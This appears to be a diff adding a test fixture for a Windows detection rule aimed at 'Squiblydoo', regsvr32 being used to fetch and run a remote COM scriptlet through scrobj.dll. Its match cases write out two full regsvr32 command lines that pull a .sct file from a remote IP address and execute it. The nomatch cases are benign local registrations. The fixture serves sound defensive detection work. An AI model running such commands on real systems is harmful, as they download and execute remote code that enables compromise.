@@ -1,0 +1,20 @@
+id: win_regsvr32_remote_scriptlet
+title: Regsvr32 Loads a Remote Scriptlet
+product: windows
+accepted_techniques:
+- T1218.010
+description: Detect regsvr32 being used to fetch and run a COM scriptlet (.sct) from a remote URL
+  through scrobj.dll, a technique known as "Squiblydoo". Registering an ordinary local DLL must
+  not alert.
+events:
+  match:
+  - Image: C:\Windows\System32\regsvr32.exe
+    CommandLine: regsvr32 /s /n /u /i:http://203.0.113.4/file.sct scrobj.dll
+    ParentImage: C:\Windows\System32\cmd.exe
+  - Image: C:\Windows\SysWOW64\regsvr32.exe
+    CommandLine: regsvr32.exe /u /n /s /i:https://198.51.100.12/a.sct scrobj.dll
+  nomatch:
+  - Image: C:\Windows\System32\regsvr32.exe
+    CommandLine: regsvr32 /s "C:\Program Files\Vendor\component.dll"
+  - Image: C:\Windows\System32\regsvr32.exe
+    CommandLine: regsvr32 /u /s C:\Windows\System32\scrobj.dll
